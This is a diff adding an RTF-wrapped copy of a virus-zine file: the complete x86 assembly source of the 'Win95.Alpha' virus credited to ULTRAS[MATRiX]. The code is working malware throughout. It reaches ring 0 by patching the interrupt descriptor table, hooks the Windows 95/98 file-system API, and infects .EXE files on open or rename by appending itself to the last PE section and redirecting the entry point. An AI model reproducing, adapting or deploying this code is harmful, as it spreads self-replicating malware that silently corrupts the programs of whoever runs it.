@@ -1,0 +1,375 @@
+{\rtf1\ansi\ansicpg1252\deff0\deflang3079{\fonttbl{\f0\fmodern\fprq1\fcharset0 Courier New;}}
+{\colortbl ;\red192\green192\blue192;}
+\viewkind4\uc1\pard\cf1\f0\fs16 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
+\par
+; Win95.Alpha virus by ULTRAS[MATRiX]\par
+; ***********************************\par
+;\par
+; + ring0-resident via IDT + SEH\par
+; + pe infection (last section appending)\par
+; + infect at file_open, file_rename\par
+; + small size\par
+; + my first ring0 virii\par
+;\par
+; Alpha resident PE infector for Win95/98, that infects files when \par
+; system opens & rename it.\par
+;\par
+; thanx: Z0MBiE, mort, Mixa\par
+\par
+\par
+\par
+\par
+\tab\tab .386p\par
+\tab\tab .model\tab flat\par
+\tab\tab .code\par
+\par
+\par
+start:\tab\tab pushad\tab\tab\tab\tab ; save all regs\par
+\tab\tab pushfd\par
+\par
+\tab\tab call\tab set_seh\tab\tab\tab ; setup SEH frame\par
+\tab\tab mov\tab esp, [esp+8]\tab\tab ; if error? restore\par
+\tab\tab jmp\tab res_seh\par
+\par
+set_seh:\tab push\tab dword ptr fs:[0]\tab ; save old exception ptr\par
+\tab\tab mov\tab fs:[0], esp\tab\tab ; set ptr to our exception handler\par
+\par
+\tab\tab call\tab delta1\tab\tab\tab ; get delta offset\par
+delta1:\tab\tab pop\tab ebp\par
+\tab\tab sub\tab ebp, offset delta1\par
+\par
+\tab\tab\tab\tab\tab\tab ; modify interrupt descriptor table(idt)\par
+\tab\tab push\tab edx\par
+\tab\tab sidt\tab [esp-2]\tab\tab\tab ; get idt\par
+\tab\tab pop\tab edx\tab\tab\tab ; edx = start of IDT\par
+\tab\tab add\tab edx, (5*8)+4\tab\tab ; get interrupt vector\par
+\tab\tab mov\tab ebx, [edx]\par
+\tab\tab mov\tab bx, [edx-4]\par
+\par
+\tab\tab lea\tab edi, [ebp+ring0]\par
+\tab\tab mov\tab [edx-4], di\par
+\tab\tab shr\tab edi, 16\tab\tab\tab ; modify exception\par
+\tab\tab mov\tab [edx+2], di\tab\tab ; entry point address\par
+\par
+\tab\tab int\tab 5\tab\tab\tab ; ring0!!!\par
+\par
+\tab\tab mov\tab [edx-4], bx\tab\tab ; restore IDT gate\par
+\tab\tab shr\tab ebx, 16\par
+\tab\tab mov\tab [edx+2], bx\par
+\par
+res_seh:\tab pop\tab dword ptr fs:[0]\tab ; restore original SEH frame\par
+\tab\tab pop\tab edx\tab\tab\tab ; fixup stack\par
+\par
+host:\tab\tab popfd\par
+\tab\tab popad\tab\tab\tab\tab ; restore all regs\par
+\par
+\tab\tab db\tab 68h\par
+ibase\tab\tab dd\tab offset hostz\par
+\tab\tab ret\par
+\par
+ring0:\tab\tab pushad\tab\tab\tab\tab ; save all regs\par
+\tab\tab call\tab delta2\par
+delta2:\tab\tab pop\tab ebp\par
+\tab\tab sub\tab ebp, offset delta2\par
+\par
+\tab\tab mov\tab eax, dr0\par
+\tab\tab cmp\tab eax, '1EAD'\tab\tab ; already resident\par
+\tab\tab jz\tab shit\par
+\par
+\tab\tab push\tab virz\tab\tab\tab ; size to allocate\par
+vxdcall1:\tab int\tab 20h\par
+\tab\tab dw\tab 000Dh\par
+\tab\tab dw\tab 0040h\tab\tab\tab ; allocate memory\par
+\tab\tab pop\tab ecx\tab\tab\tab ; just to restore stack\par
+\tab\tab or\tab eax, eax\tab\tab ; did we make it?\par
+\tab\tab jz\tab shit\tab\tab\tab ; back to ring3\par
+\par
+\tab\tab mov\tab [ebp+pm], byte ptr 0\par
+\par
+\tab\tab push\tab eax\par
+\tab\tab mov\tab edi, eax\tab\tab ; where move virus\par
+\tab\tab lea\tab esi, [ebp+start]\tab ; esi = start of virus\par
+\tab\tab mov\tab ecx, virus_size\par
+\tab\tab rep\tab movsb\tab\tab\tab ; copy virus\par
+\tab\tab pop\tab edi\par
+\par
+\tab\tab lea\tab ecx, [edi+api_hook-start]\tab ; install new handler\par
+\tab\tab push\tab ecx\par
+vxdcall2:\tab int\tab 20h\tab\tab\tab\tab ; install my file system api hook\par
+\tab\tab dw\tab 0067h\par
+\tab\tab dw\tab 0040h\tab\tab\tab\tab ; install api hook\par
+\tab\tab pop\tab ecx\tab\tab\tab\tab ; restore stack\par
+\tab\tab mov\tab [edi+nexthook-start], eax\tab ; save the old hook handler\par
+\tab\tab mov\tab eax, "1EAD"\tab\tab\tab ; mark as resident\par
+\tab\tab mov\tab dr0, eax\par
+\par
+shit:\tab\tab popad\tab\tab\tab\tab\tab ; restore regs\par
+\tab\tab iretd\tab\tab\tab\tab\tab ; get out of ring0\par
+\par
+api_hook:\tab enter\tab 20h, 00h\tab\tab ; get parametrs off stack\par
+\tab\tab push\tab dword ptr [ebp+1Ch]\par
+\tab\tab push\tab dword ptr [ebp+18h]\par
+\tab\tab push\tab dword ptr [ebp+14h]\par
+\tab\tab push\tab dword ptr [ebp+10h]\par
+\tab\tab push\tab dword ptr [ebp+0Ch]\par
+\tab\tab push\tab dword ptr [ebp+08h]\par
+\par
+\tab\tab mov\tab eax, [ebp+0Ch]\par
+\tab\tab cmp\tab eax, 24h\tab\tab ; file open?\par
+\tab\tab je\tab infect\par
+\tab\tab cmp\tab eax, 25h\tab\tab ; file rename?\par
+\tab\tab je\tab infect\par
+\tab\tab jmp\tab bz\par
+\par
+\par
+infect:\tab\tab pushad\tab\tab\tab\tab ; save all regs\par
+\tab\tab call\tab delta3\par
+delta3:\tab\tab pop\tab ebx\par
+\tab\tab sub\tab ebx, offset delta3\par
+\par
+\tab\tab cmp\tab byte ptr [ebx+pm], 0\par
+\tab\tab jne\tab pushnback\par
+\tab\tab inc\tab byte ptr [ebx+pm]\par
+\par
+\tab\tab pushad\tab\tab\tab\tab ; save all regs\par
+\tab\tab call\tab path_inf\par
+\tab\tab call\tab infector\par
+\tab\tab popad\tab\tab\tab\tab ; restore all regs\par
+\par
+\tab\tab dec\tab byte ptr [ebx+pm]\par
+pushnback:\tab popad\tab\tab\tab\tab ; restore all regs\par
+\par
+\par
+bz:\tab\tab db\tab 0B8h\par
+nexthook\tab dd\tab 0\par
+\tab\tab call\tab [eax]\tab\tab\tab ; call old hook address\par
+\tab\tab add\tab esp, 18h\tab\tab ; restore stack\par
+\tab\tab leave\par
+\tab\tab ret\par
+\par
+pm\tab\tab db\tab 0\par
+\par
+path_inf:\tab pushad\tab\tab\tab\tab ; save all regs\par
+\tab\tab lea\tab edi, [ebx+file_name]\tab ; get filepath's drive number\par
+\tab\tab mov\tab eax, [ebp+10h]\par
+\tab\tab cmp\tab al, 0FFh\par
+\tab\tab je\tab no_path\par
+\tab\tab cmp\tab al, 0\par
+\tab\tab je\tab no_path\par
+\tab\tab add\tab al, 'A'-1\par
+\tab\tab cld\par
+\tab\tab stosb\par
+\tab\tab mov\tab al, ':'\par
+\tab\tab stosb\par
+\par
+no_path:\tab push\tab 0\tab\tab\tab ; prepare for unicode conversion\par
+\tab\tab push\tab 100h\tab\tab\tab ; maximum filename\par
+\tab\tab mov\tab eax, [ebp+1Ch]\tab\tab ; get IOREQ\par
+\tab\tab mov\tab eax, [eax+0Ch]\par
+\tab\tab add\tab eax, 4\par
+\tab\tab push\tab eax\par
+\tab\tab push\tab edi\par
+vxdcall3:\tab int\tab 20h\tab\tab\tab ; convert name\par
+\tab\tab dw\tab 0041h\par
+\tab\tab dw\tab 0040h\par
+\tab\tab add\tab esp, 10h\par
+\tab\tab add\tab edi, eax\par
+\tab\tab xor\tab eax, eax\par
+\tab\tab stosb\par
+\par
+\tab\tab popad\tab\tab\tab\tab ; restore all regs\par
+\tab\tab ret\par
+\par
+infector:\tab lea\tab edi, [ebx+file_name]\par
+ext:\tab\tab cmp\tab [edi], byte ptr 0\par
+\tab\tab je\tab testz\par
+\tab\tab inc\tab edi\par
+\tab\tab jmp\tab ext\par
+\par
+testz:\tab\tab cmp\tab [edi-4], 'EXE.'\tab\tab ; exe?\par
+\tab\tab jne\tab bred\par
+\par
+\tab\tab ;cmp\tab [edi-4], 'XXX.'\tab\tab ; test file?\par
+\tab\tab ;jne\tab bred\par
+\par
+\par
+\tab\tab mov\tab eax, 4300h\tab\tab ; get attributes of the file\par
+\tab\tab lea\tab esi, [ebx+file_name]\par
+\tab\tab call\tab R0_FileI0\par
+\par
+\tab\tab push\tab esi\par
+\tab\tab push\tab ecx\par
+\tab\tab mov\tab eax, 4301h\tab\tab ; clear attributes\par
+\tab\tab xor\tab ecx, ecx\par
+\tab\tab call\tab R0_FileI0\par
+\par
+\tab\tab lea\tab esi, [ebx+file_name] \par
+\tab\tab mov\tab eax, 0D500h\tab\tab ; R0_OPENCREATFILE\par
+\tab\tab mov\tab ebx, 2\par
+\tab\tab xor\tab ecx, ecx\tab\tab ; file attribute\par
+\tab\tab mov\tab edx, 1\par
+\tab\tab call\tab R0_FileI0\par
+\tab\tab jc\tab atribut\par
+\tab\tab xchg\tab eax, ebx\tab\tab ; eax = file handle\par
+\par
+\tab\tab call\tab delta4\par
+delta4:\tab\tab pop\tab ebp\par
+\tab\tab sub\tab ebp, offset delta4\par
+\par
+\tab\tab mov\tab eax, 0D600h\tab\tab ; R0_READFILE\par
+\tab\tab mov\tab ecx, 4\tab\tab\tab ; bytes to read\par
+\tab\tab mov\tab edx, 3Ch\tab\tab ; position in file\par
+\tab\tab lea\tab esi, [ebp+pehead]\tab ; buffer to read to\par
+\tab\tab call\tab R0_FileI0\par
+\par
+\tab\tab mov\tab eax, 0D600h\par
+\tab\tab mov\tab edx, [ebp+pehead]\par
+\tab\tab lea\tab esi, [ebp+header]\par
+\tab\tab mov\tab ecx, 400h\par
+\tab\tab call\tab R0_FileI0\par
+\par
+\tab\tab cmp\tab [esi], dword ptr 00004550h\tab ; make sure it is a pe\par
+\tab\tab jne\tab close\par
+\tab\tab cmp\tab [esi+44h], '1EAD'\tab ; already infected?\par
+\tab\tab je\tab close\par
+\tab\tab mov\tab [esi+44h], '1EAD'\tab ; inf.marker\par
+\tab\tab mov\tab edi, esi\par
+\par
+\tab\tab mov\tab eax, [edi+34h]\par
+\tab\tab add\tab eax, [edi+28h]\par
+\tab\tab mov\tab [ibase+ebp], eax\par
+\par
+\tab\tab movzx\tab eax, word ptr [edi+06h]\par
+\tab\tab dec\tab eax\par
+\tab\tab mov\tab ecx, 40\par
+\tab\tab mul\tab ecx\par
+\tab\tab add\tab eax, 18h\par
+\tab\tab movzx\tab ecx, word ptr [edi+14h]\par
+\tab\tab add\tab eax, ecx\par
+\tab\tab add\tab esi, eax\par
+\par
+\tab\tab mov\tab eax, 0D800h\tab\tab ; get file size\par
+\tab\tab call\tab R0_FileI0\par
+\par
+\tab\tab mov\tab ecx, [edi+3Ch]\par
+\tab\tab xor\tab edx, edx\par
+\tab\tab div\tab ecx\par
+\tab\tab or\tab edx, edx\par
+\tab\tab jz\tab $+3\par
+\tab\tab inc\tab eax\par
+\tab\tab mul\tab ecx\par
+\tab\tab shl\tab edx, 16\par
+\tab\tab add\tab edx, eax\par
+\par
+\tab\tab push\tab esi\par
+\tab\tab push\tab edi\par
+\par
+\tab\tab cld\par
+\tab\tab lea\tab esi, [ebp+vxdtable]\par
+\tab\tab mov\tab ecx, vxdtabsize\par
+loop_:\tab\tab lodsd\par
+\tab\tab lea\tab edi, [eax+ebp]\par
+\tab\tab mov\tab ax, 20CDh\par
+\tab\tab stosw\par
+\tab\tab lodsd\par
+\tab\tab stosd\par
+\tab\tab loop\tab loop_\par
+\par
+\tab\tab mov\tab eax, 0D601h\par
+\tab\tab mov\tab ecx, virus_size\par
+\tab\tab lea\tab esi, [ebp+start]\par
+\tab\tab call\tab R0_FileI0\par
+\par
+\tab\tab pop\tab edi\par
+\tab\tab pop\tab esi\par
+\par
+\tab\tab sub\tab edx, [esi+14h]\par
+\tab\tab mov\tab [esi+10h], edx\par
+\par
+\tab\tab add\tab edx, [esi+0Ch]\par
+\tab\tab mov\tab [edi+28h], edx\par
+\par
+\tab\tab mov\tab eax, [esi+10h]\par
+\tab\tab cmp\tab [esi+08h], eax\par
+\tab\tab jae\tab skip\par
+\tab\tab mov\tab [esi+08h], eax\par
+\par
+skip:\tab\tab mov\tab ecx, [edi+3Ch]\par
+\tab\tab mov\tab eax, virus_size\par
+\tab\tab xor\tab edx, edx\par
+\tab\tab div\tab ecx\par
+\tab\tab or\tab edx, edx\par
+\tab\tab jz\tab $+3\par
+\tab\tab inc\tab eax\par
+\tab\tab mul\tab ecx\par
+\tab\tab add\tab [esi+10h], eax\par
+\par
+\tab\tab mov\tab ecx, [edi+38h]\par
+\tab\tab mov\tab eax, virus_size\par
+\tab\tab xor\tab edx, edx\par
+\tab\tab div\tab ecx\par
+\tab\tab or\tab edx, edx\par
+\tab\tab jz\tab $+3\par
+\tab\tab inc\tab eax\par
+\tab\tab mul\tab ecx\par
+\tab\tab add\tab [esi+08h], eax\par
+\par
+\tab\tab mov\tab eax, [esi+08h]\par
+\tab\tab add\tab eax, [esi+0Ch]\par
+\tab\tab mov\tab [edi+50h], eax\par
+\par
+\tab\tab mov\tab eax, 0D601h\tab\tab ; write the modified header \par
+\tab\tab mov\tab ecx, 400h\tab\tab ; to the file\par
+\tab\tab mov\tab edx, [ebp+pehead]\par
+\tab\tab lea\tab esi, [ebp+header]\par
+\tab\tab call\tab R0_FileI0\par
+\par
+\par
+close:\tab\tab mov\tab eax, 0D700h\tab\tab ; close file\par
+\tab\tab call\tab R0_FileI0\par
+\par
+atribut:\tab pop\tab ecx\par
+\tab\tab pop\tab esi\par
+\tab\tab mov\tab eax, 4301h\tab\tab ; restore its attributes\par
+\tab\tab call\tab R0_FileI0\par
+\par
+bred:\tab\tab ret\par
+\par
+\par
+Copyright       db      'Alpha by ULTRAS[MATRiX]', 0\par
+\par
+R0_FileI0:\par
+vxdcall4:\tab int\tab 20h\par
+\tab\tab dw\tab 0032h\par
+\tab\tab dw\tab 0040h\par
+\tab\tab ret\par
+\par
+\par
+vxdtable:\tab dd\tab offset vxdcall1\par
+\tab\tab dd\tab 0040000Dh\par
+\tab\tab dd\tab offset vxdcall2\par
+\tab\tab dd\tab 00400067h\par
+\tab\tab dd\tab offset vxdcall3\par
+\tab\tab dd\tab 00400041h\par
+\tab\tab dd\tab offset vxdcall4\par
+\tab\tab dd\tab 00400032h\par
+vxdtabsize\tab =\tab ($-vxdtable)/8\par
+\par
+\par
+virus_size\tab =\tab $-start\par
+\par
+pehead\tab\tab dd\tab 0\par
+file_name\tab db\tab 100h dup (0)\par
+header\tab\tab db\tab 400h dup (0)\par
+\par
+virz\tab\tab =\tab $-start\par
+hostz:\tab\tab ret\par
+\par
+\tab\tab end\tab start\par
+\par
+;  [ULTRAS] (c) 2000\par
+; What`s my age again?\par
+\par
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=\par
+}
+ 
